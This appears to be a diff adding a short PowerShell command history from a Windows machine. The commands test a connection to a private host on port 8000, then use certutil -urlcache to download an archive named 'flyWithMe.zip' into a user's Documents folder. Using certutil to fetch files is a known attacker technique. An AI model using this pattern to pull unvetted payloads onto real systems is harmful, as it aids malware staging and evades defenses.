@@ -1,0 +1,10 @@
+cd ~
+Test-NetConnection 192.168.204.151 -Port 8000
+pwd
+cd .\Documents\
+pwd
+certutil -urlcache -split -f "http://192.168.204.151:8000/flyWithMe.zip" "C:\Users\dudeh\Documents"
+certutil -urlcache -split -f "http://192.168.204.151:8000/flyWithMe.zip" "C:\Users\dudeh\Documents"
+certutil -urlcache -split -f "http://192.168.204.151:8000/flyWithMe.zip" "C:\Users\dudeh\Documents\flyWithMe.zip"
+pwd
+Get-Item "C:\Users\dudeh\Documents\flyWithMe.zip"
